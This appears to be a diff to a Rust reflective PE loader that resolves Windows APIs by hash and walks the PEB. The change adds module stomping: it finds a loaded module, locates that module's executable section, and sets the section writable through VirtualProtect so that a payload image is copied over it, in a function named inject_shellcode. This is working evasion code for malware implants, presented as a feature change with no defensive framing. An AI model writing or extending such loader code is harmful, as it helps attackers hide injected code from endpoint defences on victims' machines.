@@ -22,7 +22,7 @@ use crate::api_hash::{
     HASH_VIRTUAL_ALLOC, HASH_VIRTUAL_PROTECT, HASH_LOAD_LIBRARY_A,
     HASH_GET_PROC_ADDRESS, HASH_EXIT_THREAD, HASH_TLS_ALLOC, HASH_TLS_SET_VALUE,
 };
-use crate::peb_walk::find_kernel32;
+use crate::peb_walk::{find_kernel32, find_stomp_target};
 
 // ── Win32 constants ───────────────────────────────────────────────────────────
 const MEM_COMMIT:   u32 = 0x00001000;
@@ -69,8 +69,7 @@ unsafe fn pe_opt(pe: *const u8) -> *const u8 {
     pe_nt(pe).add(24)
 }
 
-#[inline(always)]
-unsafe fn pe_num_sections(pe: *const u8) -> u16 {
+pub(crate) unsafe fn pe_num_sections(pe: *const u8) -> u16 {
     // FileHeader.NumberOfSections at NT+4+2 = NT+6
     (pe_nt(pe).add(6) as *const u16).read_unaligned()
 }
@@ -82,9 +81,46 @@ unsafe fn pe_size_opt_hdr(pe: *const u8) -> u16 {
 }
 
 /// Pointer to first IMAGE_SECTION_HEADER (each is 40 bytes).
-#[inline(always)]
-unsafe fn pe_first_section(pe: *const u8) -> *const u8 {
+pub(crate) unsafe fn pe_first_section(pe: *const u8) -> *const u8 {
     pe_nt(pe).add(4 + 20 + pe_size_opt_hdr(pe) as usize)
+}
+
+
+unsafe fn find_rx_section_offset(module_base: *const u8) -> u32 {
+    for i in 0..pe_num_sections(module_base) {
+        let sec = pe_first_section(module_base).add(i as usize * 40);
+        let chars = (sec.add(36) as *const u32).read_unaligned();
+
+
+        if (chars & SCN_MEM_EXECUTE) != 0 && (chars & SCN_MEM_READ) != 0
+        {
+            
+            return (sec.add(12) as *const u32).read_unaligned();
+        }
+    }
+    0
+}
+
+fn inject_shellcode(vp: FnVirtualProtect, size_of_image: usize) -> *mut u8 {
+
+    let module_base = unsafe { find_stomp_target(size_of_image) };
+    if module_base.is_null() { 
+        return core::ptr::null_mut(); 
+    }
+    
+    let rx_section_offset = unsafe { find_rx_section_offset(module_base) };
+
+    let mut injection_address = unsafe { module_base.offset(rx_section_offset as isize) as *mut u8 };
+
+    let mut old_perms = 0;
+    let mut region_size: usize = size_of_image; // Define the region size as SIZE_T
+
+    unsafe {
+        vp(injection_address, region_size, PAGE_READWRITE, &mut old_perms)
+    };
+
+    return injection_address;
+
 }
 
 // ── Main loader function ──────────────────────────────────────────────────────
@@ -126,9 +162,9 @@ pub unsafe extern "C" fn loader_main(blob_base: *const u8) {
     let first_section     = pe_first_section(pe);
 
     // ── Step 4: Allocate RW image region ──────────────────────────────────────
-    let alloc = va(core::ptr::null_mut(), size_of_image, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    let alloc = inject_shellcode(vp, size_of_image);
     if alloc.is_null() { return; }
-
+    
     // ── Step 5a: Copy PE headers ──────────────────────────────────────────────
     raw_copy(alloc, pe, size_of_headers);
 
